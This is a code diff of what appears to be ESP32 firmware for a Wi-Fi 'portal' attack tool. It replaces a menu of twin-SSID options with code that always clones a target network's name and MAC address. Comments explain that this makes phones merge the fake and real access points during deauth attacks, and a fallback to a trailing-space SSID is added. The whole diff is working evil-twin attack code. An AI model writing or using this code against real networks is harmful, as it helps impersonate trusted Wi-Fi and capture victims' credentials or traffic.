@@ -1675,39 +1675,14 @@ void portalTest(UI &ui) {
   bool hideClone = false;
   bool bssidFail = false;
   if (mode != 2) {
-    static const char *twinNames[] = {"SAME NAME", "INVISIBLE", "GUEST SUFFIX",
-                                      "CLONE BSSID"};
-    int twin = ui.menu("TWIN SSID", twinNames, 4, true);
-    if (twin < 0) {
-      WiFi.mode(WIFI_OFF);
-      return;
-    }
-    if (twin == 3) {
-      size_t n = utf8Trim(apSsid.c_str(), 32);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      cloneBssid = true;
-    } else if (twin == 1) {
-      // Hidden AP: the name is not broadcast at all, yet a phone that already
-      // has the profile still joins it. The name must stay exact - a hidden
-      // network with a trailing space is a different profile and never matches.
-      size_t n = utf8Trim(apSsid.c_str(), 32);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      hideClone = true;
-    } else if (twin == 0) {
-      // Trailing space keeps the clone a separate profile from the saved WPA2
-      // one, at the cost of a duplicate row in the phone's scan list.
-      size_t n = utf8Trim(apSsid.c_str(), 30);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      apSsid += " ";
-    } else if (twin == 2) {
-      size_t n = utf8Trim(apSsid.c_str(), 26);
-      apSsid = apSsid.substring(0, n);
-      apSsid += "_Guest";
-      shownSsid = apSsid;
-    }
+    // Both deauth modes go straight to a BSSID clone: same name, same MAC.
+    // That is the setup where the phone merges the clone and the real AP into
+    // one entry and the original stops being separately visible, which is the
+    // whole point of the deauth modes.
+    size_t n = utf8Trim(apSsid.c_str(), 32);
+    apSsid = apSsid.substring(0, n);
+    shownSsid = apSsid;
+    cloneBssid = true;
   }
 
   String apPass;
@@ -1752,8 +1727,26 @@ void portalTest(UI &ui) {
     uint8_t m[6];
     memcpy(m, target.bssid, 6);
     esp_err_t e = esp_wifi_set_mac(WIFI_IF_AP, m);
-    Serial.printf("[PORTAL] clone bssid err=%d\n", (int)e);
-    bssidFail = (e != ESP_OK);
+    Serial.printf("[PORTAL] clone bssid live err=%d\n", (int)e);
+    if (e != ESP_OK) {
+      esp_wifi_stop();
+      delay(60);
+      e = esp_wifi_set_mac(WIFI_IF_AP, m);
+      Serial.printf("[PORTAL] clone bssid stopped err=%d\n", (int)e);
+      esp_wifi_start();
+      delay(80);
+    }
+    uint8_t cur[6] = {0};
+    esp_wifi_get_mac(WIFI_IF_AP, cur);
+    bssidFail = (memcmp(cur, m, 6) != 0);
+    if (bssidFail) {
+      // Could not take the address, so fall back to the trailing-space trick.
+      // Same look on screen, a separate profile to the phone, no key fight.
+      apSsid += " ";
+      Serial.println("[PORTAL] bssid refused - falling back to spaced SSID");
+    }
+    Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
+                  cur[0], cur[1], cur[2], cur[3], cur[4], cur[5]);
   }
 
   WiFi.mode(WIFI_AP);
